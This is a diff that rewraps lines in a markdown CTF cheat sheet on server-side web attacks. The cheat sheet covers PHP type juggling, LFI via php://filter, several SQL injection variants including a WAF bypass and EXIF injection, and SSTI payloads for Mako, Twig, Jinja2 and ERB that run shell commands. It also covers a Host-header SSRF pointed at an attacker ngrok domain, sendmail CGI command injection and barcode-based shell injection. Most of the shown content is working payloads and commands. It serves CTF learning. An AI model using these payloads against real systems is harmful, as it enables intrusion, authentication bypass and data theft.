@@ -9,19 +9,25 @@
   - [Hex Encoding for Quote Bypass](#hex-encoding-for-quote-bypass)
   - [Second-Order SQL Injection](#second-order-sql-injection)
   - [SQLi LIKE Character Brute-Force](#sqli-like-character-brute-force)
-  - [MySQL Column Truncation (VolgaCTF 2014)](#mysql-column-truncation-volgactf-2014)
+  - [MySQL Column Truncation (VolgaCTF
+    2014)](#mysql-column-truncation-volgactf-2014)
   - [SQLi to SSTI Chain](#sqli-to-ssti-chain)
-  - [MySQL information_schema.processList Trick](#mysql-information_schemaprocesslist-trick)
-  - [WAF Bypass via XML Entity Encoding (Crypto-Cat)](#waf-bypass-via-xml-entity-encoding-crypto-cat)
-  - [SQLi via EXIF Metadata Injection (29c3 CTF 2012)](#sqli-via-exif-metadata-injection-29c3-ctf-2012)
+  - [MySQL information_schema.processList
+    Trick](#mysql-information_schemaprocesslist-trick)
+  - [WAF Bypass via XML Entity Encoding
+    (Crypto-Cat)](#waf-bypass-via-xml-entity-encoding-crypto-cat)
+  - [SQLi via EXIF Metadata Injection (29c3 CTF
+    2012)](#sqli-via-exif-metadata-injection-29c3-ctf-2012)
 - [SSTI (Server-Side Template Injection)](#ssti-server-side-template-injection)
   - [Jinja2 RCE](#jinja2-rce)
   - [Go Template Injection](#go-template-injection)
   - [EJS Server-Side Template Injection](#ejs-server-side-template-injection)
-  - [ERB SSTI + Sequel::DATABASES Bypass (BearCatCTF 2026)](#erb-ssti--sequeldatabases-bypass-bearcatctf-2026)
+  - [ERB SSTI + Sequel::DATABASES Bypass (BearCatCTF
+    2026)](#erb-ssti--sequeldatabases-bypass-bearcatctf-2026)
   - [Mako SSTI](#mako-ssti)
   - [Twig SSTI](#twig-ssti)
-  - [SSTI Quote Filter Bypass via `__dict__.update()` (ApoorvCTF 2026)](#ssti-quote-filter-bypass-via-__dict__update-apoorvctf-2026)
+  - [SSTI Quote Filter Bypass via `__dict__.update()` (ApoorvCTF
+    2026)](#ssti-quote-filter-bypass-via-__dict__update-apoorvctf-2026)
 - [SSRF](#ssrf)
   - [Host Header SSRF (MireaCTF)](#host-header-ssrf-mireactf)
   - [DNS Rebinding for TOCTOU](#dns-rebinding-for-toctou)
@@ -32,16 +38,27 @@
 - [Command Injection](#command-injection)
   - [Newline Bypass](#newline-bypass)
   - [Incomplete Blocklist Bypass](#incomplete-blocklist-bypass)
-  - [Sendmail Parameter Injection via CGI (SECCON 2015)](#sendmail-parameter-injection-via-cgi-seccon-2015)
-  - [Multi-Barcode Concatenation to Shell Injection (BSidesSF 2024)](#multi-barcode-concatenation-to-shell-injection-bsidessf-2024)
+  - [Sendmail Parameter Injection via CGI (SECCON
+    2015)](#sendmail-parameter-injection-via-cgi-seccon-2015)
+  - [Multi-Barcode Concatenation to Shell Injection (BSidesSF
+    2024)](#multi-barcode-concatenation-to-shell-injection-bsidessf-2024)
 
-For code execution attacks (Ruby/Perl/JS/LaTeX/Prolog injection, PHP preg_replace /e, ReDoS, file upload to RCE, PHP deserialization, XPath injection, Thymeleaf SpEL SSTI, SQLi keyword fragmentation, SQL WHERE bypass, SQL via DNS), see [server-side-exec.md](server-side-exec.md). For deserialization attacks (Java, Pickle) and race conditions, see [server-side-deser.md](server-side-deser.md). For CVE-specific exploits, path traversal bypasses, Flask/Werkzeug debug, and other advanced techniques, see [server-side-advanced.md](server-side-advanced.md).
+For code execution attacks (Ruby/Perl/JS/LaTeX/Prolog injection, PHP
+preg_replace /e, ReDoS, file upload to RCE, PHP deserialization, XPath
+injection, Thymeleaf SpEL SSTI, SQLi keyword fragmentation, SQL WHERE bypass,
+SQL via DNS), see [server-side-exec.md](server-side-exec.md). For
+deserialization attacks (Java, Pickle) and race conditions, see
+[server-side-deser.md](server-side-deser.md). For CVE-specific exploits, path
+traversal bypasses, Flask/Werkzeug debug, and other advanced techniques, see
+[server-side-advanced.md](server-side-advanced.md).
 
 ---
 
 ## PHP Type Juggling
 
-**Pattern:** PHP loose comparison (`==`) performs implicit type conversion, leading to unexpected equality results that bypass authentication and validation checks.
+**Pattern:** PHP loose comparison (`==`) performs implicit type conversion,
+leading to unexpected equality results that bypass authentication and validation
+checks.
 
 **Comparison table (all `true` with `==`):**
 
@@ -85,13 +102,16 @@ curl http://target/login -d 'password[]=anything'
 
 **Prevention:** Use strict comparison (`===`) which checks both value and type.
 
-**Key insight:** Always test `0`, `""`, `NULL`, `[]`, and `"0e..."` magic hash values against PHP comparison endpoints. JSON `Content-Type` allows sending integer `0` where the application expects a string.
+**Key insight:** Always test `0`, `""`, `NULL`, `[]`, and `"0e..."` magic hash
+values against PHP comparison endpoints. JSON `Content-Type` allows sending
+integer `0` where the application expects a string.
 
 ---
 
 ## PHP File Inclusion / php://filter
 
-**Pattern:** PHP `include`, `require`, `require_once` accept dynamic paths. Combined with `php://filter`, leak source code without execution.
+**Pattern:** PHP `include`, `require`, `require_once` accept dynamic paths.
+Combined with `php://filter`, leak source code without execution.
 
 **Basic LFI:**
 
@@ -129,7 +149,9 @@ php://filter/convert.iconv.UTF-8.CSISO2022KR|convert.base64-encode|..../resource
 php://filter/convert.base64-encode/resource=index  # Source code
 ```
 
-**Key insight:** `php://filter/convert.base64-encode/resource=` is the most reliable way to read PHP source code through an LFI — base64 encoding prevents the included file from being executed as PHP.
+**Key insight:** `php://filter/convert.base64-encode/resource=` is the most
+reliable way to read PHP source code through an LFI — base64 encoding prevents
+the included file from being executed as PHP.
 
 ---
 
@@ -154,9 +176,11 @@ username=asd\&password=) union select 1, 0x7b7b73656c662e5f5f696e69745f5f7d7d#
 
 ### Second-Order SQL Injection
 
-**Pattern (Second Breakfast):** Inject SQL in username during registration, triggers on profile view.
+**Pattern (Second Breakfast):** Inject SQL in username during registration,
+triggers on profile view.
 
-1. Register with malicious username: `' UNION select flag, CURRENT_TIMESTAMP from flags where 'a'='a`
+1. Register with malicious username: `' UNION select flag, CURRENT_TIMESTAMP
+   from flags where 'a'='a`
 2. Login normally
 3. View profile → injected SQL executes in query using stored username
 
@@ -181,7 +205,10 @@ s.post("https://target.com/change-password", data={
 # Result: admin password changed
 ```
 
-**Key insight:** Second-order SQLi occurs when input is safely stored but later retrieved and used in a new query without escaping. Look for registration→profile update flows, stored preferences used in queries, or any feature that reads back user-controlled data from the database.
+**Key insight:** Second-order SQLi occurs when input is safely stored but later
+retrieved and used in a new query without escaping. Look for
+registration→profile update flows, stored preferences used in queries, or any
+feature that reads back user-controlled data from the database.
 
 ### SQLi LIKE Character Brute-Force
 
@@ -196,7 +223,10 @@ for pos in range(length):
 
 ### MySQL Column Truncation (VolgaCTF 2014)
 
-**Pattern:** Registration form backed by MySQL `VARCHAR(N)`. MySQL silently truncates strings longer than N characters, and ignores trailing spaces in string comparison. Register as `"admin" + spaces + junk` to create a duplicate "admin" row with an attacker-controlled password.
+**Pattern:** Registration form backed by MySQL `VARCHAR(N)`. MySQL silently
+truncates strings longer than N characters, and ignores trailing spaces in
+string comparison. Register as `"admin" + spaces + junk` to create a duplicate
+"admin" row with an attacker-controlled password.
 
 ```bash
 # VARCHAR(20) column — pad "admin" (5 chars) to exceed column width
@@ -213,11 +243,19 @@ curl -X POST http://target/login -d 'login=admin&password=attacker123'
 **Why it works:**
 
 1. MySQL `VARCHAR(N)` truncates input to N characters on INSERT
-2. MySQL ignores trailing spaces in `=` comparisons (SQL standard PAD SPACE behavior)
-3. `"admin" + 50 spaces + "x"` truncates to `"admin" + spaces` → matches `"admin"`
-4. The application now has two rows matching "admin" — the original and the attacker's
+2. MySQL ignores trailing spaces in `=` comparisons (SQL standard PAD SPACE
+   behavior)
+3. `"admin" + 50 spaces + "x"` truncates to `"admin" + spaces` → matches
+   `"admin"`
+4. The application now has two rows matching "admin" — the original and the
+   attacker's
 
-**Key insight:** MySQL's PAD SPACE collation means `"admin" = "admin     "` evaluates to true. Combined with silent `VARCHAR` truncation, registering with a space-padded username creates a second account that the application treats as the original admin. This bypasses registration duplicate checks that use `WHERE username = ?` (since the padded version isn't an exact match before truncation). Fixed in MySQL 8.0+ with `NO_PAD` collations.
+**Key insight:** MySQL's PAD SPACE collation means `"admin" = "admin "`
+evaluates to true. Combined with silent `VARCHAR` truncation, registering with a
+space-padded username creates a second account that the application treats as
+the original admin. This bypasses registration duplicate checks that use `WHERE
+username = ?` (since the padded version isn't an exact match before truncation).
+Fixed in MySQL 8.0+ with `NO_PAD` collations.
 
 ### SQLi to SSTI Chain
 
@@ -238,7 +276,9 @@ SELECT substring(info, 315, 579) FROM information_schema.processList WHERE id=co
 
 ### WAF Bypass via XML Entity Encoding (Crypto-Cat)
 
-When SQL keywords (`UNION`, `SELECT`) are blocked by a WAF, encode them as XML hex character references. The XML parser decodes entities before the SQL engine processes the query:
+When SQL keywords (`UNION`, `SELECT`) are blocked by a WAF, encode them as XML
+hex character references. The XML parser decodes entities before the SQL engine
+processes the query:
 
 ```xml
 <storeId>
@@ -257,13 +297,20 @@ This decodes to `1 UNION SELECT username FROM users` after XML processing.
 | FROM | `&#x46;&#x52;&#x4f;&#x4d;` |
 | WHERE | `&#x57;&#x48;&#x45;&#x52;&#x45;` |
 
-**Key insight:** WAF inspects raw XML bytes and blocks keyword patterns, but the XML parser decodes `&#xNN;` entities before passing values to the SQL layer. Any endpoint accepting XML input (SOAP, REST with XML body, stock check APIs) is a candidate.
+**Key insight:** WAF inspects raw XML bytes and blocks keyword patterns, but the
+XML parser decodes `&#xNN;` entities before passing values to the SQL layer. Any
+endpoint accepting XML input (SOAP, REST with XML body, stock check APIs) is a
+candidate.
 
-**With sqlmap:** Use the `hexentities` tamper script. To prevent `&amp;` double-encoding of entities, modify `sqlmap/lib/request/connect.py`.
+**With sqlmap:** Use the `hexentities` tamper script. To prevent `&amp;`
+double-encoding of entities, modify `sqlmap/lib/request/connect.py`.
 
 ### SQLi via EXIF Metadata Injection (29c3 CTF 2012)
 
-**Pattern:** Application extracts EXIF metadata from uploaded images (e.g., Comment, Artist, Description, Copyright) and inserts the values into SQL queries without sanitization. SQL payloads embedded in EXIF fields bypass WAFs that only inspect HTTP request bodies and URL parameters.
+**Pattern:** Application extracts EXIF metadata from uploaded images (e.g.,
+Comment, Artist, Description, Copyright) and inserts the values into SQL queries
+without sanitization. SQL payloads embedded in EXIF fields bypass WAFs that only
+inspect HTTP request bodies and URL parameters.
 
 **Injecting SQL into EXIF fields:**
 
@@ -280,9 +327,15 @@ exiftool -Copyright="' UNION SELECT flag FROM flags--" image.jpg
 exiftool -XMP-dc:Description="' UNION SELECT 1,2,3--" image.jpg
 ```
 
-**Key insight:** Image galleries, photo management apps, and any upload endpoint that stores or displays EXIF data may feed metadata directly into SQL queries. WAFs and input filters typically inspect form fields and URL parameters but not binary file content. The EXIF fields survive re-encoding unless the application explicitly strips metadata (e.g., with `exiftool -all=`).
+**Key insight:** Image galleries, photo management apps, and any upload endpoint
+that stores or displays EXIF data may feed metadata directly into SQL queries.
+WAFs and input filters typically inspect form fields and URL parameters but not
+binary file content. The EXIF fields survive re-encoding unless the application
+explicitly strips metadata (e.g., with `exiftool -all=`).
 
-**Detection:** Upload endpoint that displays metadata (camera model, description, location) after upload. Check if special characters in EXIF fields cause SQL errors in the response.
+**Detection:** Upload endpoint that displays metadata (camera model,
+description, location) after upload. Check if special characters in EXIF fields
+cause SQL errors in the response.
 
 ---
 
@@ -311,7 +364,8 @@ exiftool -XMP-dc:Description="' UNION SELECT 1,2,3--" image.jpg
 
 ### EJS Server-Side Template Injection
 
-**Pattern (Checking It Twice):** User input passed to `ejs.render()` in error paths.
+**Pattern (Checking It Twice):** User input passed to `ejs.render()` in error
+paths.
 
 ```javascript
 <%- global.process.mainModule.require('./db.js').queryDb('SELECT * FROM table').map(row=>row.col1+row.col2).join(" ") %>
@@ -319,9 +373,12 @@ exiftool -XMP-dc:Description="' UNION SELECT 1,2,3--" image.jpg
 
 ### ERB SSTI + Sequel::DATABASES Bypass (BearCatCTF 2026)
 
-**Pattern (Treasure Hunt 5):** Sinatra (Ruby) app uses ERB templates. ERBSandbox restricts direct database access, but `Sequel::DATABASES` global list is unrestricted.
+**Pattern (Treasure Hunt 5):** Sinatra (Ruby) app uses ERB templates. ERBSandbox
+restricts direct database access, but `Sequel::DATABASES` global list is
+unrestricted.
 
-**Detection:** Ruby/Sinatra app, `require 'erb'` in source. Cookie or parameter reflected in rendered response.
+**Detection:** Ruby/Sinatra app, `require 'erb'` in source. Cookie or parameter
+reflected in rendered response.
 
 ```bash
 # Confirm SSTI
@@ -339,7 +396,11 @@ curl --cookie 'name=<%= Sequel::DATABASES.first.schema(:players) %>' ...
 curl --cookie 'name=<%= Sequel::DATABASES.first[:players].all %>' ...
 ```
 
-**Key insight:** Even when ERB sandboxes block `DB` or `DATABASE` constants, `Sequel::DATABASES` is a global array listing all open Sequel connections. It bypasses variable-name-based restrictions. In Sinatra, `<%= ... %>` tags in cookies or parameters that are reflected through ERB templates are common SSTI vectors.
+**Key insight:** Even when ERB sandboxes block `DB` or `DATABASE` constants,
+`Sequel::DATABASES` is a global array listing all open Sequel connections. It
+bypasses variable-name-based restrictions. In Sinatra, `<%= ... %>` tags in
+cookies or parameters that are reflected through ERB templates are common SSTI
+vectors.
 
 ### Mako SSTI
 
@@ -357,7 +418,9 @@ ${7*7}  # Returns 49
 ${__import__('os').popen('cat /flag.txt').read()}
 ```
 
-**Key insight:** Mako templates (Python) execute Python code directly inside `${}` or `<% %>` blocks — no sandbox, no class traversal needed. Detection identical to Jinja2 (`${7*7}`) but payloads are plain Python.
+**Key insight:** Mako templates (Python) execute Python code directly inside
+`${}` or `<% %>` blocks — no sandbox, no class traversal needed. Detection
+identical to Jinja2 (`${7*7}`) but payloads are plain Python.
 
 ### Twig SSTI
 
@@ -377,11 +440,15 @@ ${__import__('os').popen('cat /flag.txt').read()}
 {{['cat /flag.txt']|map('passthru')|join}}
 ```
 
-**Key insight:** Distinguish Twig from Jinja2 via `{{7*'7'}}` — Twig repeats the string (`7777777`), Jinja2 returns `49`. Twig 3.x removed `_self.env` access; use `|map('system')` filter chain instead.
+**Key insight:** Distinguish Twig from Jinja2 via `{{7*'7'}}` — Twig repeats the
+string (`7777777`), Jinja2 returns `49`. Twig 3.x removed `_self.env` access;
+use `|map('system')` filter chain instead.
 
 ### SSTI Quote Filter Bypass via `__dict__.update()` (ApoorvCTF 2026)
 
-**Pattern (KameHame-Hack):** Jinja2 SSTI where quotes are filtered, preventing string arguments. Use Python keyword arguments to bypass — `__dict__.update(key=value)` requires no quotes.
+**Pattern (KameHame-Hack):** Jinja2 SSTI where quotes are filtered, preventing
+string arguments. Use Python keyword arguments to bypass —
+`__dict__.update(key=value)` requires no quotes.
 
 ```python
 # Quotes filtered → can't do {{ config['SECRET_KEY'] }} or string args
@@ -391,11 +458,16 @@ ${__import__('os').popen('cat /flag.txt').read()}
 
 **How it works:**
 
-1. `player.__dict__.update(power_level=9999999)` — modifies object attribute directly via keyword arg (no quotes needed)
-2. `or player.name` — `dict.update()` returns `None` (falsy), so Jinja2 renders `player.name` as output
+1. `player.__dict__.update(power_level=9999999)` — modifies object attribute
+   directly via keyword arg (no quotes needed)
+2. `or player.name` — `dict.update()` returns `None` (falsy), so Jinja2 renders
+   `player.name` as output
 3. The attribute change persists across requests in the session
 
-**Key insight:** When SSTI filters block quotes/strings, Python's keyword argument syntax (`func(key=value)`) operates without any string delimiters. `__dict__.update()` can modify any object attribute to bypass application logic (e.g., game state, auth checks, permission levels).
+**Key insight:** When SSTI filters block quotes/strings, Python's keyword
+argument syntax (`func(key=value)`) operates without any string delimiters.
+`__dict__.update()` can modify any object attribute to bypass application logic
+(e.g., game state, auth checks, permission levels).
 
 ---
 
@@ -403,7 +475,8 @@ ${__import__('os').popen('cat /flag.txt').read()}
 
 ### Host Header SSRF (MireaCTF)
 
-Server-side code uses the HTTP `Host` header to construct internal validation requests:
+Server-side code uses the HTTP `Host` header to construct internal validation
+requests:
 
 ```go
 // Vulnerable: uses client-controlled Host header for internal request
@@ -425,15 +498,22 @@ response, err := http.Get("http://" + c.Request.Host + "/validate")
    app.run(host='0.0.0.0', port=5000)
    ```
 
-2. Expose via ngrok or public VPS, then send the request with a spoofed Host header:
+2. Expose via ngrok or public VPS, then send the request with a spoofed Host
+   header:
 
    ```bash
    curl -H "Host: attacker.ngrok-free.app" https://target/api/secret-object
    ```
 
-**Key insight:** The server makes an internal HTTP request to `http://<Host-header>/validate` instead of `http://localhost/validate`. By setting the Host header to an attacker-controlled domain, the validation request goes to the attacker's server, which returns `{"access": true}`. This bypasses IP-based access controls entirely.
+**Key insight:** The server makes an internal HTTP request to
+`http://<Host-header>/validate` instead of `http://localhost/validate`. By
+setting the Host header to an attacker-controlled domain, the validation request
+goes to the attacker's server, which returns `{"access": true}`. This bypasses
+IP-based access controls entirely.
 
-**Detection:** Server code that builds URLs from `request.Host`, `request.headers['Host']`, `c.Request.Host` (Go/Gin), or `$_SERVER['HTTP_HOST']` (PHP) for internal service calls.
+**Detection:** Server code that builds URLs from `request.Host`,
+`request.headers['Host']`, `c.Request.Host` (Go/Gin), or `$_SERVER['HTTP_HOST']`
+(PHP) for internal service calls.
 
 ---
 
@@ -447,7 +527,8 @@ requests.post(f"{TARGET}/trigger", json={"webhook_id": webhook_id})
 
 ### Curl Redirect Chain Bypass
 
-After `CURLOPT_MAXREDIRS` exceeded, some implementations make one more unvalidated request:
+After `CURLOPT_MAXREDIRS` exceeded, some implementations make one more
+unvalidated request:
 
 ```c
 case CURLE_TOO_MANY_REDIRECTS:
@@ -510,21 +591,29 @@ mail=' -bp|ls SECRETS #
 mail=' -bp|cat SECRETS/backdoor123.php #
 ```
 
-The `-bp` flag forces sendmail into queue-print mode (non-interactive), and `|` pipes to shell. Discovery chain: find `.cgi_bak` backup files to read source → identify injection point → execute commands.
+The `-bp` flag forces sendmail into queue-print mode (non-interactive), and `|`
+pipes to shell. Discovery chain: find `.cgi_bak` backup files to read source →
+identify injection point → execute commands.
 
 ### Multi-Barcode Concatenation to Shell Injection (BSidesSF 2024)
 
-When a service processes images containing barcodes (via zbar/zxing), multiple barcodes in one image get concatenated into a single string. Exploit by combining a valid barcode with a malicious Code128 barcode:
+When a service processes images containing barcodes (via zbar/zxing), multiple
+barcodes in one image get concatenated into a single string. Exploit by
+combining a valid barcode with a malicious Code128 barcode:
 
-1. **Create valid barcode:** Generate UPC/EAN-13 barcode that passes type validation
-2. **Create injection barcode:** Generate Code128 barcode containing shell metacharacters:
+1. **Create valid barcode:** Generate UPC/EAN-13 barcode that passes type
+   validation
+2. **Create injection barcode:** Generate Code128 barcode containing shell
+   metacharacters:
 
    ```
    test", "node": "hi'; cat /flag > /tmp/out; #
    ```
 
-3. **Combine into single image:** `montage valid.png malicious.png -tile 2x1 combined.png`
-4. **Upload:** Scanner reads both barcodes, concatenates values, and passes to a system() call or JSON parser
+3. **Combine into single image:** `montage valid.png malicious.png -tile 2x1
+   combined.png`
+4. **Upload:** Scanner reads both barcodes, concatenates values, and passes to a
+   system() call or JSON parser
 
 ```bash
 # Generate Code128 barcode with injection payload
@@ -538,8 +627,14 @@ code.save('inject')
 montage valid_upc.png inject.png -tile 2x1 -geometry +0+0 payload.png
 ```
 
-**Key insight:** Barcode libraries process ALL detected barcodes in an image. Type validation (e.g., "must be UPC") may only check the first barcode, while concatenated output from all barcodes flows into downstream processing. This is analogous to HTTP parameter pollution but for visual data.
+**Key insight:** Barcode libraries process ALL detected barcodes in an image.
+Type validation (e.g., "must be UPC") may only check the first barcode, while
+concatenated output from all barcodes flows into downstream processing. This is
+analogous to HTTP parameter pollution but for visual data.
 
 ---
 
-*See also: [server-side-exec.md](server-side-exec.md) for code execution attacks (Ruby/Perl/JS/LaTeX/Prolog injection, PHP preg_replace /e, ReDoS, file upload to RCE, PHP deserialization, XPath injection, Thymeleaf SpEL SSTI, SQLi keyword fragmentation, SQL WHERE bypass, SQL via DNS, and more).*
+*See also: [server-side-exec.md](server-side-exec.md) for code execution attacks
+(Ruby/Perl/JS/LaTeX/Prolog injection, PHP preg_replace /e, ReDoS, file upload to
+RCE, PHP deserialization, XPath injection, Thymeleaf SpEL SSTI, SQLi keyword
+fragmentation, SQL WHERE bypass, SQL via DNS, and more).*
